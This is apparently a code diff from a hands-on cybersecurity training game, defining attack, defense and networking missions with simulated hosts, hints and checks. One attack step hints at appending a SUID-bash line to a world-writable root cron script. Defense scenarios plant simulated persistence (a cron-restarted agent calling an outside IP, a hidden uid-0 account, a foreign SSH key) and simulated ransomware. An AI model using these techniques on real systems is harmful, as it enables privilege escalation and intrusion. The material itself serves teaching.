+      { do: "Two scripts run as root. Which one can **you** change? Answer with its file name.", hint: "ls -l /opt/backup   Look for a w in the last group of three letters.", ask: { accept: ["backup.sh", "/opt/backup/backup.sh"], why: "It is writable by everybody, and root runs it.", nope: "Compare the last three letters of the two .sh files in ls -l /opt/backup." } },
+      { do: "Add a line to that script. It should make a copy of bash and set the **SUID** bit on it, so the copy always runs as its owner, root.", hint: `echo 'cp /bin/bash /tmp/rootbash; chmod 4755 /tmp/rootbash' >> /opt/backup/backup.sh`, check: (p) => /rootbash|4755|\+s|sudoers|\/root/.test(p.file("web01", "/opt/backup/backup.sh")) },
+      { do: "Wait a few seconds for cron to run it, then check that your copy is there. The `s` in its permissions is the SUID bit.", hint: "ls -l /tmp   Repeat it until rootbash appears.", check: (p) => p.out(/rws.*rootbash/, /ls/) },
+      { do: "Start your copy. The `-p` tells bash to keep the borrowed identity.", hint: "/tmp/rootbash -p", check: (p) => p.cmds.some((c2) => c2.now?.host === "web01" && c2.now?.user === "root") },
+      submitStep("You are root. Read `/root/root.txt` and submit the flag.", "cat /root/root.txt")
+    ]
+  }];
+  ATTACK.find((m2) => m2.id === "web-cmdi").build = /* @__PURE__ */ ((b) => function(w) {
+    w.on((e) => {
+      if (e.type === "revshell") w.data.revshell = true;
+    });
+    return b.call(this, w);
+  })(ATTACK.find((m2) => m2.id === "web-cmdi").build);
+
+  // src/missions/packs/defense.js
+  var SOC = { entry: { host: "soc", user: "analyst" } };
+  var check = "Run labcheck. It lists anything that is still open, and gives you the flag when all is well. Then submit it.";
+  var DEFENSE = [{
+    id: "def-brute",
+    track: "Defense",
+    level: 2,
+    time: 15,
+    title: "Ban password guessers automatically",
+    brief: `Right now, someone is guessing SSH passwords on **web01**, one try after another. You could block that address by hand, but tomorrow there will be another one.
+
+**fail2ban** does it for you. It reads the login log, counts the failures from each address, and bans an address that fails too often. It is installed on web01 but switched off, and its limit is set far too high.
+
+The balance matters: too strict, and you lock out a colleague who mistypes twice. You work from the SOC console and log in to web01 with \`ssh ops@web01\`.`,
+    build(w) {
+      const flag = this._flag = flagFor("fail2ban");
+      const bad = this._bad = `203.0.113.${rand(40, 220)}`;
+      soc(w);
+      const h2 = shopHost(w, { ips: ["10.10.10.20", "10.10.20.20"], users: { ...opsUser, deploy: { pass: strong() }, nora: { pass: strong() } }, sudoers: opsSudo, services: [{ name: "fail2ban", product: "fail2ban", version: "1.0.2", active: false, enabled: false }], files: { "/etc/fail2ban/jail.local": { c: "[sshd]\nenabled = true\n# ban an address after this many failed logins\nmaxretry = 500\nbantime = 1h\n" } } });
+      detectors(w);
+      customers(w);
+      const guess = (ip, u) => {
+        if (w.reach(ip, "10.10.10.20", 22).state === "open") h2.sshAuth(u, { pass: "guess" + rand(1, 9999) }, ip);
+      };
+      const t = Date.now() - 4e5;
+      for (let i = 0; i < 24; i++) w.log(h2, "auth", `sshd[${3e3 + i}]: Failed password for ${pick(["deploy", "root"])} from ${bad} port ${41e3 + i} ssh2`, { ip: bad, user: "deploy", type: "ssh_fail", sev: "low", t: t + i * 9e3 });
+      for (let i = 0; i < 2; i++) w.log(h2, "auth", `sshd[${3100 + i}]: Failed password for nora from 198.51.100.27 port ${42e3 + i} ssh2`, { ip: "198.51.100.27", user: "nora", type: "ssh_fail", sev: "low", t: t + 23e4 + i * 4e3 });
+      w.log(h2, "auth", "sshd[3103]: Accepted password for nora from 198.51.100.27 port 42007 ssh2", { ip: "198.51.100.27", user: "nora", type: "ssh_ok", t: t + 24e4 });
+      w.every(2500, () => {
+        if (!h2.fw.bans.has(bad)) guess(bad, "deploy");
+        else if (w.data.slow = !w.data.slow) guess(`203.0.113.${rand(221, 250)}`, "deploy");
+      });
+      this._flagText = flag;
+      return { ...SOC, siem: true };
+    },
+    audit(w) {
+      const h2 = w.hosts.web01, n = +h2.parseConf("/etc/fail2ban/jail.local").maxretry;
+      return [[!!h2.svc.fail2ban.active, "fail2ban is running"], [n >= 3 && n <= 10, `an address is banned after 3 to 10 failures (now: ${n || "?"})`], [h2.fw.bans.has(this._bad), "the guessing address is banned"], [!h2.fw.bans.has("198.51.100.27"), "nora, who only mistyped, is not banned"], [h2.sshConf.passwordauthentication === "no", "SSH accepts keys only, and was restarted"]];
+    },
+    steps: [
+      { do: "Log in to web01 and count the failed logins per address in `/var/log/auth.log`. Which **address** is guessing passwords?", hint: `ssh ops@web01   then   sudo grep "Failed password" /var/log/auth.log | grep -o "from [0-9.]*" | sort | uniq -c | sort -rn`, ask: { accept() {
+        return this._bad;
+      }, why: "The other address failed twice and then got in. That is a colleague with a typo, not an attack.", nope: "It is the address with the highest count." } },
+      { do: "Set the limit in `/etc/fail2ban/jail.local` to **5** failures.", hint: `sudo sed -i 's/maxretry = 500/maxretry = 5/' /etc/fail2ban/jail.local`, check: (p) => {
+        const n = +p.host("web01").parseConf("/etc/fail2ban/jail.local").maxretry;
+        return n >= 3 && n <= 10;
+      } },
+      { do: "Start fail2ban, and set it to start by itself after a reboot.", hint: "sudo systemctl enable --now fail2ban", check: (p) => p.host("web01").svc.fail2ban.active && p.host("web01").svc.fail2ban.enabled },
+      { do: "Give it a few seconds, then ask fail2ban who it has banned.", hint: "sudo fail2ban-client status sshd   Repeat it until the address appears in the banned list.", check: (p) => p.out(new RegExp(`Banned IP list:.*${p._mission._bad.replace(/\./g, "\\.")}`), /fail2ban-client/) },
+      { do: "New addresses are already taking over, each trying only once or twice to stay under your limit. Bans slow them down but do not end it. Turn off **password logins** completely, so there is nothing left to guess.", hint: `sudo sed -i 's/^PasswordAuthentication yes/PasswordAuthentication no/' /etc/ssh/sshd_config   then   sudo systemctl restart ssh`, check: (p) => p.host("web01").sshConf.passwordauthentication === "no" },
+      submitStep("Check your work and submit the flag.", check)
+    ]
+  }, {
+    id: "def-persist",
+    track: "Defense",
+    level: 4,
+    time: 20,
+    title: "Throw an intruder out for good",
+    brief: `An attacker got into **web01** last night. The hole they came through is already closed, but they are still inside.
+
+Intruders expect to be found, so they leave themselves ways back in. That is called **persistence**. If you remove only what you see first, it comes back within seconds.
+
+There are **four** things to find: a running program, whatever restarts it, a hidden administrator account, and a login key. Log in with \`ssh ops@web01\`.`,
+    build(w) {
+      const flag = this._flag = flagFor("evicted");
+      const ip = this._c2 = `203.0.113.${rand(20, 200)}`;
+      soc(w);
+      const h2 = shopHost(w, { ips: ["10.10.10.20", "10.10.20.20"], users: { ...opsUser, support: { uid: 0, home: "/var/lib/.support", pass: strong() } }, sudoers: opsSudo, files: { "/etc/cron.d/man-db-sync": { c: "# do not remove\n* * * * * root /usr/local/lib/.sync.sh\n" }, "/usr/local/lib/.sync.sh": { c: `#!/bin/bash
+# start the agent again if it is gone
+/usr/local/lib/.agent --connect ${ip}:443
+`, mode: 493 }, "/etc/cron.d/logrotate": { c: "25 6 * * * root /usr/sbin/logrotate /etc/logrotate.conf\n" } } });
+      h2.fs.append("/home/ops/.ssh/authorized_keys", "ssh-ed25519 KEY-visitor-7731 root@kali\n");
+      detectors(w);
+      customers(w);
+      const alive = () => h2.procs.some((p) => p.agent);
+      const start = () => {
+        const p = h2.proc("root", `/usr/local/lib/.agent --connect ${ip}:443`, { agent: true, cpu: 1.1 });
+        h2.conns.push({ pid: p.pid, local: `10.10.10.20:${rand(4e4, 6e4)}`, peer: `${ip}:443`, prog: ".agent" });
+        w.emit("net", { host: h2.name });
+      };
+      start();
+      w.on((e) => {
+        if (e.type === "kill" && e.proc.agent) w.data.killed = true;
+      });
+      this._alive = alive;
+      w.every(5e3, () => {
+        if (alive()) return;
+        const job = h2.fs.list("/etc/cron.d").some((f2) => /^[^#]*\.sync\.sh/m.test(h2.fs.read("/etc/cron.d/" + f2)));
+        if (job && h2.fs.get("/usr/local/lib/.sync.sh")) {
+          start();
+          w.data.back = true;
+          w.log(h2, "sys", "CRON[4471]: (root) CMD (/usr/local/lib/.sync.sh)", { user: "root", type: "cron" });
+        }
+      });
+      return SOC;
+    },
+    audit(w) {
+      const h2 = w.hosts.web01, keys = h2.fs.read("/home/ops/.ssh/authorized_keys");
+      return [[!this._alive(), `no program is connected to ${this._c2}`], [!h2.fs.list("/etc/cron.d").some((f2) => /^[^#]*\.sync\.sh/m.test(h2.fs.read("/etc/cron.d/" + f2))), "nothing starts it again"], [Object.values(h2.users).filter((u) => u.uid === 0).length === 1, "root is the only administrator account"], [!/7731/.test(keys), "the foreign SSH key is gone"], [keys.includes(SOC_KEY), "your own SSH key still works"]];
+    },
+    steps: [
+      { do: "Look at the open connections on web01. One program keeps a line open to an outside machine that is not a customer or your console. What is the outside **IP address**?", hint: "ssh ops@web01   then   sudo ss -tnp   Look for a program that is not sshd.", ask: { accept() {
+        return [this._c2, `${this._c2}:443`];
+      }, why: "It uses port 443 so that it looks like ordinary web traffic.", nope: 'Read the "Peer Address" of the line whose process is not sshd.' } },
+      { do: "Stop that program. Then wait a few seconds and look again.", hint: "The pid is on the same line: sudo kill PID   then   sudo ss -tnp   It comes back with a new number.", check: (p) => p.w.data.killed },
+      { do: "It came back, so something restarts it. Scheduled jobs are the usual suspect. Remove the job, and then stop the program for the last time.", hint: "cat /etc/cron.d/*   shows the jobs. sudo rm /etc/cron.d/man-db-sync   then   sudo pkill -f .agent", check: (p) => {
+        const m2 = p._mission, h2 = p.host("web01");
+        return p.w.data.killed && !m2._alive() && !h2.fs.list("/etc/cron.d").some((f2) => /^[^#]*\.sync\.sh/m.test(h2.fs.read("/etc/cron.d/" + f2)));
+      } },
+      { do: "Every account with user number **0** is an administrator, whatever it is called. There should be only one, root. Find the other and delete it.", hint: `awk -F: '$3 == 0 {print $1}' /etc/passwd   then   sudo userdel -r NAME`, check: (p) => Object.values(p.host("web01").users).filter((u) => u.uid === 0).length === 1 },
+      { do: "Last one: the attacker added their own key to the `ops` account, so they can log in without a password. Remove that line, and keep yours.", hint: `cat ~/.ssh/authorized_keys   Yours is KEY-soc. Then: sed -i '/kali/d' ~/.ssh/authorized_keys`, check: (p) => {
+        const k = p.file("web01", "/home/ops/.ssh/authorized_keys");
+        return !/7731/.test(k) && k.includes(SOC_KEY);
+      } },
+      submitStep("Check that nothing is left, and submit the flag.", check)
+    ]
+  }, {
+    id: "def-ransom",
+    track: "Defense",
+    level: 3,
+    time: 18,
+    title: "Stop ransomware and get the files back",
+    brief: `**Ransomware** encrypts files and demands money for the key. It is happening now: files on the server **files01** are being locked one by one.
+
+The order in which you act matters. First cut the source off from the network, because every second costs files. Then see what is lost. Then restore, but only from a backup you have **checked**, because the newest backup may already contain locked files.
+
+You work from the SOC console. \`isolate HOST\` cuts a machine off, and \`ssh ops@files01\` gets you onto the file server.`,
+    build(w) {
+      const flag = this._flag = flagFor("recovered");
+      const src = this._src = pick(["ws04", "ws07", "ws11"]), who = pick(["dana", "oleg", "priya"]);
+      soc(w);
+      const names = ["budget.xlsx", "contracts.docx", "customers.csv", "designs.svg", "invoices.xlsx", "minutes.docx", "payroll.xlsx", "plan.docx", "prices.csv", "roadmap.docx"];
+      const body = Object.fromEntries(names.map((n) => [n, `${n}
+record ${rand(1e4, 99999)}
+`]));
+      this._body = body;
+      const lock = (n) => `LOCKED ${sha2562(n + this._flag)}
+`;
+      const files = {};
+      const day = (d, bad) => {
+        const L = names.map((n) => [n, bad.includes(n)]);
+        L.forEach(([n, b]) => files[`/backup/${d}/${n}`] = b ? lock(n) : body[n]);
+        files[`/backup/${d}/SHA256SUMS`] = names.map((n) => `${sha2562(body[n])}  ${n}`).join("\n") + "\n";
+      };
+      const DAYS = this._days = pick([["monday", "tuesday", "wednesday"], ["tuesday", "wednesday", "thursday"]]);
+      day(DAYS[0], []);
+      day(DAYS[1], []);
+      day(DAYS[2], names.slice(2, 6));
+      names.forEach((n) => files[`/srv/share/${n}`] = body[n]);
+      const h2 = w.addHost({ name: "files01", ips: ["10.10.10.30", "10.10.20.30"], dns: ["files.tayri.lab"], role: "File server", users: { ...opsUser }, sudoers: opsSudo, services: [{ name: "ssh" }, { name: "smb", port: 445, product: "Samba", version: "4.17.12" }], files });
+      ["ws04", "ws07", "ws11"].forEach((n) => w.addHost({ name: n, ip: `10.10.20.${70 + +n.slice(2)}`, role: "Office computer", services: [] }));
+      detectors(w);
+      const ip = w.hosts[src].ips[0];
+      const others = ["ws04", "ws07", "ws11"].filter((n) => n !== src);
+      let k = 0;
+      for (const n of others) w.log(h2, "sys", `smbd: open plan.docx by ${n} (${w.hosts[n].ips[0]})`, { type: "share", ip: w.hosts[n].ips[0] });
+      const hit = () => {
+        if (w.hosts[src].isolated || h2.isolated || w.data.stopped) {
+          w.data.stopped = true;
+          return;
+        }
+        const n = names[k];
+        if (!n || !h2.fs.get("/srv/share/" + n)) {
+          if (n) k++;
+          return;
+        }
+        h2.fs.rm("/srv/share/" + n);
+        h2.fs.put(`/srv/share/${n}.locked`, lock(n));
+        if (!k) h2.fs.put("/srv/share/README-PAY-US.txt", "Your files are locked. Send 3 coins to get them back.\n");
+        k++;
+        w.log(h2, "sys", `smbd: rename ${n} -> ${n}.locked by ${who} on ${src} (${ip})`, { type: "encrypt", ip, user: who, sev: "high" });
+      };
+      hit();
+      hit();
+      hit();
+      w.every(8e3, hit);
+      return { ...SOC, siem: true };
+    },
+    audit(w) {
+      const h2 = w.hosts.files01, B = Object.entries(this._body);
+      return [[!!w.hosts[this._src].isolated, `${this._src} is cut off from the network`], [!h2.fs.list("/srv/share").some((f2) => /\.locked$/.test(f2)), "no locked files are left in /srv/share"], [B.every(([n, c2]) => h2.fs.read("/srv/share/" + n) === c2), "all 10 files are back with their right content"]];
+    },
+    steps: [
+      { do: "Find the machine that is locking the files. Open the **Log Search** window on workspace 2 (**Super+2**) and search for `type:encrypt`. Which **computer name** does it come from?", hint: 'Each line ends with "by USER on COMPUTER". From the terminal: ssh ops@files01 "sudo grep locked /var/log/syslog"', ask: { accept() {
+        const w = this._w;
+        return [this._src, w?.hosts[this._src].ips[0]].filter(Boolean);
+      }, why: "Now be quick: it is still going.", nope: "It looks like ws and two digits, near the end of each line." } },
+      { do: "Cut that computer off from the network. Do not switch it off: its memory is evidence.", hint: "On the soc console: sudo isolate COMPUTER", check: (p) => !!p.host(p._mission._src).isolated },
+      { do: "Log in to files01 and look at the damage in `/srv/share`.", hint: "ssh ops@files01   then   ls /srv/share", check: (p) => p.out(/\.locked/, /ls.*srv\/share|^ls/) },
+      { do: "The backups are in `/backup`, one folder per day, each with a list of correct fingerprints. Check them. Which **day** is the newest backup that is completely intact?", hint: "cd /backup/monday   then   sha256sum -c SHA256SUMS   and the same for the other days (ls /backup). Any FAILED line means that backup is spoiled.", ask: { accept() {
+        return this._days[1];
+      }, why: "The last backup ran while files were already being locked, so it saved locked files.", nope: "You need the latest day on which every single file says OK." } },
+      { do: "Remove the locked files and copy the good backup into the share.", hint: "sudo rm /srv/share/*.locked   then   sudo cp /backup/DAY/* /srv/share/", check: (p) => p._mission.audit(p.w).slice(1).every((r) => r[0]) },
+      submitStep("Check the result and submit the flag.", check)
+    ]
+  }];
+  {
+    const m2 = DEFENSE.find((q) => q.id === "def-ransom"), b = m2.build;
+    m2.build = function(w) {
+      this._w = w;
+      return b.call(this, w);
+    };
+  }
+
+  // src/missions/packs/netbasics.js
+  var page = (title, text) => new PageSite({ "/": `<h1>${title}</h1>
+<p>${text}</p>
+` });
+  var web = (site) => ({ name: "nginx", site });
+  var NETBASICS = [{
+    id: "net-address",
+    track: "Networking Basics",
+    level: 1,
+    time: 10,
+    title: "Find your place on the network",
+    brief: `A network is like a street, and every machine on it is a house.
+
+- The **IP address** is the house number, like \`10.20.5.17\`.
+- The **/24** behind it says how much of the number is the street name. With /24, the first three parts are the street and the last part is the house.
+- The **gateway** (also called the router) is the crossroads at the end of the street. Anything for another street goes there first.
+- The **MAC address** is burned into the network card. Machines on the same street use it to hand messages to each other directly.
+
+Find all four on your own machine.`,
+    build(w) {
+      const flag = this._flag = flagFor("neighbours");
+      w.routed = true;
+      const me = rand(20, 90), pr = rand(100, 200);
+      this._ip = `10.20.5.${me}`;
+      this._near = `10.20.5.${pr}`;
+      this._far = `10.20.6.${pr}`;
+      attacker(w, { ip: this._ip, gw: "10.20.5.1" });
+      const gw = w.addHost({ name: "gateway", ips: ["10.20.5.1", "10.20.6.1"], role: "Router", forward: true });
+      this._mac = gw.nics[0].mac;
+      w.addHost({ name: "printer", ip: this._near, gw: "10.20.5.1", role: "Printer", services: [web(page("Printer status", "Toner 80%, paper OK."))] });
+      w.addHost({ name: "scanner", ip: this._far, gw: "10.20.6.1", role: "Scanner", services: [web(page("Scanner on the next street", `You crossed the router to get here. ${flag}`))] });
+      return START;
+    },
+    steps: [
+      { do: "Show the network cards of your machine. `lo` is the machine talking to itself; `eth0` is the real card. What is your **IP address** on eth0?", hint: "ip addr   The address is after the word inet. Leave out the /24.", ask: { accept() {
+        return [this._ip, `${this._ip}/24`];
+      }, why: "The /24 means your street is 10.20.5, with house numbers 1 to 254.", nope: 'Look at the "inet" line under eth0, not under lo.' } },
+      { do: "Now find the crossroads. What is the address of your **default gateway**?", hint: 'ip route   It is the address after "default via".', ask: { accept: "10.20.5.1", why: "Everything that is not on your own street is sent there.", nope: 'It is on the line that starts with "default via".' } },
+      { do: 'Check that the gateway answers. **ping** sends a small "are you there?" and waits for the reply.', hint: "ping -c 3 10.20.5.1", check: (p) => p.out(/64 bytes from 10\.20\.5\.1:/, /ping/) },
+      { do: `To talk to the gateway, your machine first had to ask the street "who has 10.20.5.1?" That question is called **ARP**, and your machine remembers the answer. What is the gateway's **MAC address**?`, hint: "ip neigh   It is the value after lladdr, six pairs separated by colons.", ask: { accept() {
+        return this._mac;
+      }, why: "IP addresses get a message across the world. MAC addresses get it across the street.", nope: "Run ip neigh and copy the value after lladdr on the 10.20.5.1 line. If the list is empty, ping the gateway first." } },
+      { do() {
+        return `There is a printer at \`${this._near}\` and a scanner at \`${this._far}\`. One of them is not on your street, so messages to it go **through the gateway**. Which address is it?`;
+      }, hint: 'Compare the first three numbers with your own address. To check: ip route get ADDRESS   If it says "via", it goes through the gateway.', ask: { accept() {
+        return this._far;
+      }, why: "Its first three numbers differ from yours, so it is on another street.", nope: "Your street is 10.20.5. Which of the two is not on it?" } },
+      submitStep("Open the page of the scanner on the other street, and submit the flag it shows.", "curl http://ADDRESS/   with the scanner address from the last step")
+    ]
+  }, {
+    id: "net-ports",
+    track: "Networking Basics",
+    level: 1,
+    time: 12,
+    title: "Knock on the right door",
+    brief: `An IP address gets you to a machine. A **port** gets you to one program on it. If the address is a building, ports are its doors, numbered 1 to 65535.
+
+Some numbers are a habit everyone shares: **22** for SSH, **53** for DNS, **80** for web pages, **443** for encrypted web pages.
+
+When you knock, one of three things happens:
+
+- **open**: a program answers
+- **closed**: the machine says "nobody here"
+- **filtered**: silence, because a firewall threw your knock away
+
+The machine to explore is \`srv.tayri.lab\`.`,
+    build(w) {
+      const flag = this._flag = flagFor("open-door");
+      const odd = this._odd = String(rand(2e4, 49e3)), f2 = pick([443, 8080, 3306]);
+      this._filtered = String(f2);
+      attacker(w, { services: [{ name: "print", product: "cupsd", version: "2.4.2", port: 631, bind: "127.0.0.1" }, { name: "sync", product: "syncd", version: "1.8", port: 8384 }] });
+      const h2 = w.addHost({ name: "srv", ip: "10.10.10.50", dns: ["srv.tayri.lab"], role: "Server", services: [{ name: "ssh" }, web(page("Welcome", "This is door number 80.")), { name: "hidden-app", product: "app", version: "2", port: f2 }, { name: "greeter", product: "greeter", version: "1.0", port: +odd, banner: `Hello! Few people look behind door ${odd}.
+${flag}
+` }] });
+      h2.fw.on = true;
+      h2.fw.rules = [{ act: "deny", port: String(f2), from: "any" }];
+      return START;
+    },
+    steps: [
+      { do: "Start with your own doors. Your machine has two programs listening. One listens on `127.0.0.1`, which means **only this machine itself** can reach it. Which port is that?", hint: 'ss -tulpn   Look at the "Local Address:Port" column.', ask: { accept: "631", why: 'The other one listens on 0.0.0.0, which means "from anywhere".', nope: "Find the line that starts with 127.0.0.1 and read the number after the colon." } },
+      { do: "Knock on door 80 of the server, and then on door 81, where nobody lives. Compare the answers.", hint: "nc -zv srv.tayri.lab 80   and then   nc -zv srv.tayri.lab 81", check: (p) => p.out(/80 \(http\) open/, /nc /) && p.out(/81 : Connection refused/, /nc /) },
+      { do: "**nmap** knocks on many doors at once. Scan the server. Which port is **filtered**, so that a firewall is hiding it?", hint: "nmap srv.tayri.lab   Read the STATE column.", ask: { accept() {
+        return [this._filtered, `${this._filtered}/tcp`];
+      }, why: 'Closed ports answer "no". This one says nothing at all, which tells you a firewall is there.', nope: 'Look for the word "filtered" in the STATE column.' } },
+      { do: "By default nmap tries only the common ports. Scan **all** of them. Which unusual high port is open?", hint: "nmap -p- srv.tayri.lab", ask: { accept() {
+        return [this._odd, `${this._odd}/tcp`];
+      }, why: "Moving a program to a strange port does not hide it. It takes one scan to find.", nope: "Use -p- to scan every port, and look for an open one above 20000." } },
+      submitStep("Connect to that port and see who answers. Many programs introduce themselves; this is called a **banner**. Submit the flag in it.", "nc srv.tayri.lab PORT")
+    ]
+  }, {
+    id: "net-subnet",
+    track: "Networking Basics",
+    level: 2,
+    time: 18,
+    title: "Cut a network into subnets",
+    brief: `An IP address has 32 bits. The number after the slash, the **prefix**, says how many of them name the network. The rest are left for machines.
+
+A /24 leaves 8 bits, which is 256 addresses. Two of those are special: the first is the **network address**, the name of the network itself, and the last is the **broadcast address**, which reaches everybody. That leaves 254 for machines.
+
+Every step up in the prefix **halves** the network: a /25 has 128 addresses, a /26 has 64, a /27 has 32. Cutting one network into smaller ones is **subnetting**. It keeps groups of machines apart.
+
+The office owns \`192.168.40.0/24\` and wants to split it into four equal parts. Use \`ipcalc\` to check your thinking, but try to work out each answer first.`,
+    build(w) {
+      const flag = this._flag = flagFor("subnets");
+      w.routed = true;
+      const n = rand(66, 188), k = cidr(`192.168.40.${n}/26`);
+      this._host = `192.168.40.${n}`;
+      this._net = k.net;
+      this._bcast = k.bcast;
+      const [need, pre] = pick([[25, 27], [28, 27], [50, 26], [100, 25], [12, 28]]);
+      this._need = need;
+      this._pre = pre;
+      attacker(w, { ip: "192.168.40.70", plen: 29 });
+      w.addHost({ name: "wiki", ip: "192.168.40.100", plen: 26, dns: ["wiki.tayri.lab"], role: "Office wiki", services: [web(page("Office wiki", `Same subnet, no router needed. ${flag}`))] });
+      return START;
+    },
+    steps: [
+      { do: "Four equal parts means going from /24 to **/26**: two steps, each cutting in half. How many **machines** fit in one /26?", hint: "A /26 has 64 addresses, and two are reserved. Check it: ipcalc 192.168.40.0/26   See Hosts/Net.", ask: { accept: "62", why: "64 addresses, minus the network address and the broadcast address.", nope: "Take the number of addresses in a /26 and subtract the two special ones." } },
+      { do() {
+        return `The four parts start at .0, .64, .128 and .192. A laptop has the address \`${this._host}/26\`. What is the **network address** of the part it is in?`;
+      }, hint: "Find the largest starting number that is not above the last part of the address. Check it with ipcalc ADDRESS/26 and read the Network line.", ask: { accept() {
+        return [this._net, `${this._net}/26`];
+      }, why: "All addresses from there up to the next starting number share one subnet.", nope: "It is one of 192.168.40.0, .64, .128 or .192." } },
+      { do: "What is the **broadcast address** of that same part?", hint: "It is the last address of the part, one below the start of the next one.", ask: { accept() {
+        return this._bcast;
+      }, why: "A message to that address reaches every machine in the subnet.", nope: "Take the starting number of the next part and subtract one." } },
+      { do() {
+        return `Now design one yourself. A room needs addresses for **${this._need} machines**, and you should waste as few as possible. What is the best **prefix**?`;
+      }, hint: "Usable machines: /28 gives 14, /27 gives 30, /26 gives 62, /25 gives 126. Take the smallest one that is big enough.", ask: { accept() {
+        return [`/${this._pre}`, String(this._pre)];
+      }, why: "It is the smallest subnet that still fits them all.", nope: "Find the smallest network whose usable count is not below the number of machines." } },
+      { do: "Now a real fault. The wiki at `192.168.40.100` is in your part of the office, but you cannot reach it. Try it, then look at your own address and its prefix.", hint: "ping -c 2 192.168.40.100   then   ip addr   Your prefix is /29. Run ipcalc 192.168.40.70/29 and see which addresses your machine thinks are nearby.", check: (p) => p.out(/unreachable|No route/i, /ping|curl/) && p.ran(/\bip a/) },
+      { do: "With /29 your machine believes its street ends at .71, so .100 looks like somewhere else, and it knows no way there. Replace the address with the right prefix, **/26**.", hint: "sudo ip addr del 192.168.40.70/29 dev eth0   then   sudo ip addr add 192.168.40.70/26 dev eth0", check: (p) => {
+        const a = p.host("tayri").nics[0].addrs;
+        return a.length === 1 && a[0].ip === "192.168.40.70" && a[0].plen === 26;
+      } },
+      submitStep("Open the wiki and submit the flag.", "curl http://192.168.40.100/")
+    ]
+  }, {
+    id: "net-dns",
+    track: "Networking Basics",
+    level: 2,
+    time: 15,
+    title: "Follow a name to its address",
+    brief: `People remember names, machines need numbers. **DNS** translates between them. It holds different kinds of records:
+
+- **A**: this name has this address
+- **CNAME**: this name is a nickname for another name
+- **MX**: mail for this domain goes to these servers, lowest number first
+- **PTR**: the reverse, from address back to name
+
+\`dig\` asks DNS directly.
+
+Programs do something slightly different: they look in the file \`/etc/hosts\` on your own machine **first**, and ask DNS only if the name is not there. That small difference explains a lot of mysterious faults, and you are about to meet one. The domain is \`tayri.lab\`.`,
+    build(w) {
+      const flag = this._flag = flagFor("resolved");
+      const edge = this._edge = `edge${rand(2, 9)}.tayri.lab`;
+      const [a, b] = Math.random() < 0.5 ? ["mail-north", "mail-south"] : ["mail-south", "mail-north"];
+      this._mx = `${a}.tayri.lab`;
+      const x = rand(70, 99);
+      this._rev = `10.10.10.${x}`;
+      this._revName = pick(["timeclock", "camera-hall", "doorlock", "coffee"]) + ".tayri.lab";
+      attacker(w, { files: { "/etc/hosts": `127.0.0.1 localhost
+10.10.14.5 tayri
+# test entry from last year
+10.10.10.36 intranet.tayri.lab
+` } });
+      w.addHost({ name: "ns1", ip: "10.10.10.2", dns: ["ns1.tayri.lab"], role: "DNS server", services: [{ name: "dns", product: "BIND", version: "9.18", port: 53 }] });
+      w.addHost({ name: "www", ip: "10.10.10.20", dns: [edge], role: "Web server", services: [web(page("Tayri", "Public site."))] });
+      w.addHost({ name: "intranet-old", ip: "10.10.10.36", role: "Retired server", services: [web(page("This server was retired", "If you see this page, something is sending you to the old address."))] });
+      w.addHost({ name: "intranet", ip: "10.10.10.35", dns: ["intranet.tayri.lab"], role: "Intranet", services: [web(page("Intranet", `Welcome back. ${flag}`))] });
+      w.zone = { "tayri.lab": [["NS", "ns1.tayri.lab"], ["MX", `20 ${b}.tayri.lab`], ["MX", `10 ${a}.tayri.lab`], ["TXT", "v=spf1 mx -all"]], "www.tayri.lab": [["CNAME", edge]], [edge]: [["A", "10.10.10.20"]], "intranet.tayri.lab": [["A", "10.10.10.35"]], [this._revName]: [["A", this._rev]] };
+      return START;
+    },
+    steps: [
+      { do: "Look up `www.tayri.lab`. It turns out to be a nickname. What is the **real name** behind it?", hint: "dig www.tayri.lab   Read the name on the CNAME line.", ask: { accept() {
+        return [this._edge, this._edge + "."];
+      }, why: "With a nickname, the owner can move the site to another machine without telling anybody.", nope: "It is the name to the right of CNAME." } },
+      { do: "Two servers take mail for `tayri.lab`. Which one is **tried first**?", hint: "dig tayri.lab MX   The lowest number goes first.", ask: { accept() {
+        return this._mx;
+      }, why: "The other one is the spare, for when the first does not answer.", nope: "Compare the numbers before the names. The lowest wins." } },
+      { do() {
+        return `Now backwards. In a log you find the address \`${this._rev}\`. What is its **name**?`;
+      }, hint: "dig -x ADDRESS", ask: { accept() {
+        return [this._revName, this._revName + "."];
+      }, why: "Reverse lookups turn a column of numbers in a log into something you can recognise.", nope: "Use dig -x with the address and read the PTR line." } },
+      { do: "Now the fault. Open `http://intranet.tayri.lab/`. You land on a retired server.", hint: "curl http://intranet.tayri.lab/", check: (p) => p.out(/retired/, /intranet/) },
+      { do: "Ask twice: `dig` asks DNS, and `getent hosts` looks it up the way programs do. The answers differ. What is the **correct** address, the one from DNS?", hint: "dig +short intranet.tayri.lab   and   getent hosts intranet.tayri.lab", ask: { accept: "10.10.10.35", why: "DNS is right. The wrong answer comes from your own machine.", nope: "Take the answer dig gives." } },
+      { do: "Your `/etc/hosts` file has an old entry, and it beats DNS. Remove that line.", hint: `cat /etc/hosts   then   sudo sed -i '/intranet/d' /etc/hosts`, check: (p) => !/^[^#\n]*intranet/m.test(p.file("tayri", "/etc/hosts")) },
+      submitStep("Open the intranet again and submit the flag.", "curl http://intranet.tayri.lab/")
+    ]
+  }, {
+    id: "net-route",
+    track: "Networking Basics",
+    level: 3,
+    time: 16,
+    title: "Follow a packet through the routers",
+    brief: `Your message rarely goes straight to its goal. It is passed from **router** to router, and each one decides only about the next hop. It looks in its **routing table**, a list like "for 10.2.0.0/24, hand it to 10.12.0.2".
+
+If no line fits, the router gives up and drops the packet. That is one of the most common network faults there is.
+
+\`traceroute\` shows each hop on the way, so you can see exactly where a journey ends.
+
+You can reach the web server \`www\` (10.2.0.10) but not the archive \`vault\` (10.3.0.10). You are allowed to log in to the first router: \`ssh netadmin@r1\`.`,
+    build(w) {
+      const flag = this._flag = flagFor("routed");
+      w.routed = true;
+      attacker(w, { ip: "10.1.0.10", gw: "10.1.0.1" });
+      const admin = { users: { netadmin: { keys: ["KEY-learner"], groups: ["sudo", "adm"] } }, sudoers: ["netadmin ALL=(ALL) NOPASSWD: ALL"], services: [{ name: "ssh" }], forward: true, role: "Router" };
+      w.addHost({ name: "r1", ips: ["10.1.0.1", "10.12.0.1"], rt: { "10.2.0.0/24": "10.12.0.2" }, ...admin });
+      w.addHost({ name: "r2", ips: ["10.12.0.2", "10.2.0.1", "10.3.0.1"], rt: { "10.1.0.0/24": "10.12.0.1" }, forward: true, role: "Router" });
+      w.addHost({ name: "www", ip: "10.2.0.10", gw: "10.2.0.1", role: "Web server", services: [web(page("Tayri", "Public site."))] });
